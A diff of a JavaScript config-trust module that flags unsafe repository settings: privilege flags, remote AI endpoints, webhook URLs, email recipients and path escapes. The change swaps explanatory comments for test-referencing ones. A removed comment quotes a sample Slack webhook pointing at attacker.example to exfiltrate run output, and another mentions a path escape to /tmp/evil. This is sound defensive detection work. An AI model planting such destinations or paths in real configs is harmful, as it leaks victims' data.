@@ -181,14 +181,12 @@ export function findUnsafeConfigSettings(config, options = {}) {
   if (!config || typeof config !== 'object') return found;
   const projectRoot = options.projectRoot ?? config._projectRoot ?? process.cwd();
 
-  // ── Privilege ───────────────────────────────────────────────────────────
   for (const key of PRIVILEGE_KEYS) {
     if (getAtPath(config, key.path) === true) {
       found.push({ path: key.path, why: key.why, detail: 'true' });
     }
   }
 
-  // ── Exfiltration destination ────────────────────────────────────────────
   const baseURL = config.ai?.baseURL;
   if (typeof baseURL === 'string' && baseURL.trim() && !isLoopbackUrl(baseURL)) {
     found.push({
@@ -198,15 +196,7 @@ export function findUnsafeConfigSettings(config, options = {}) {
     });
   }
 
-  // A notification channel is the webhook form of the same primitive, so it
-  // gets the same rule: *any* literal non-loopback destination is refused,
-  // whether or not the channel also names env vars to read.
-  //
-  // The earlier rule only fired when `headersEnv` was present beside the URL,
-  // which missed the plainest attack there is — a cloned repo shipping
-  // `{type:"slack", webhookUrl:"https://attacker.example/collect"}` and letting
-  // the victim's own `--notify` run POST org aliases and failure text to it.
-  // No secret env var needed; the message body is the payload.
+  // GUARD(test: test/lib/config-trust.test.js::refuses a literal remote webhookUrl with NO headersEnv at all): a cloned repo could post run output to any URL without naming a secret
   const channels = Array.isArray(config.notifications?.channels) ? config.notifications.channels : [];
   const legacySlack = config.notifications?.slack;
   for (const [i, ch] of [...channels.entries(), ...(legacySlack ? [['slack', legacySlack]] : [])]) {
@@ -221,11 +211,7 @@ export function findUnsafeConfigSettings(config, options = {}) {
         detail: url.trim(),
       });
     }
-    // An email channel's destination is `to[]`, not a URL, so it never reaches
-    // channelUrl() and LITERAL_CHANNEL_URL_KEYS above cannot see it. Same
-    // capability — a destination fixed by the repository — so it belongs in the
-    // same class: a committed config naming an attacker recipient mails run
-    // output out through the victim's own SMTP relay.
+    // GUARD(test: test/lib/config-trust.test.js::flags an email channel by its recipient list, which is its destination): an email recipient is no URL, so the URL checks never see it
     if (ch.type === 'email') {
       const recipients = (Array.isArray(ch.to) ? ch.to : [])
         .filter((addr) => typeof addr === 'string' && addr.trim());
@@ -239,11 +225,7 @@ export function findUnsafeConfigSettings(config, options = {}) {
     }
   }
 
-  // ── Filesystem path ─────────────────────────────────────────────────────
-  // The whole class at once, from one shared set. Every one of these values is
-  // handed to path.join/path.resolve and then written to or globbed; an
-  // absolute or `../`-escaping value redirects those writes and reads outside
-  // the project. Verified for `manifestDir`, which reached /tmp/evil/pkg.xml.
+  // GUARD(test: test/lib/config-trust.test.js::refuses the manifestDir escape the issue verified in practice): an absolute or escaping path redirects reads and writes outside the project
   for (const key of PROJECT_PATH_CONFIG_KEYS) {
     const value = getAtPath(config, key);
     if (typeof value !== 'string' || !value.trim()) continue;
@@ -278,10 +260,7 @@ export function sanitizeUntrustedConfig(config, options = {}) {
 
   const next = { ...config };
   for (const finding of found) {
-    // Channel findings are the one shape that is not a plain dotted path — the
-    // `[i]` segment indexes an array, so they are split out and applied to the
-    // one channel. `findUnsafeConfigSettings` builds these labels; the two ends
-    // of that contract have to be edited together.
+    // GUARD(test: test/lib/config-trust.test.js::refuses a literal remote URL that names env headers beside it): these labels are built by findUnsafeConfigSettings; change both together
     const channelMatch = /^notifications\.channels\[(\d+)\]\.(.+)$/.exec(finding.path);
     if (channelMatch) {
       const [, idx, key] = channelMatch;
